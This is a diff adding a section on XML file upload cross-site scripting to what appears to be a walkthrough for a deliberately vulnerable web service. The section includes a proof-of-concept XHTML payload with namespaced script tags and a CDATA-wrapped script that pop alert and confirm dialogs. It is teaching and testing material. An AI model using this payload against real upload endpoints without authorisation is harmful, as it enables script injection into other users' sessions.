@@ -73,3 +73,36 @@ If the same username already exists, a response such as the above is sent back t
 
 * https://www.denimgroup.com/resources/blog/2019/05/mime-sniffing-in-browsers-and-the-security-implications/
 * https://www.komodosec.com/post/mime-sniffing-xss
+
+
+
+### XML File Upload Cross-Site Scripting (XSS)
+
+It is possible to upload an XML file with XHTML to execute JavaScript
+
+```
+<html>
+	<head></head>
+	<body>
+		<something:script xmlns:something="http://www.w3.org/1999/xhtml">alert(1)</something:script>
+		<a:script xmlns:a="http://www.w3.org/1999/xhtml">alert(2)</a:script>
+		<info>
+		  <name>
+		    <value><![CDATA[<script>confirm(document.domain)</script>]]></value>
+		  </name>
+		    <description>
+		      <value>Hello</value>
+		    </description>
+		    <url>
+		      <value>http://google.com</value>
+		    </url>
+		</info>
+	</body>
+</html>
+```
+
+![xss-1](https://github.com/snoopysecurity/Public/blob/master/dvws/cxss-xml1.png)
+
+
+
+![xss-2](https://github.com/snoopysecurity/Public/blob/master/dvws/cxss-xml2.png)
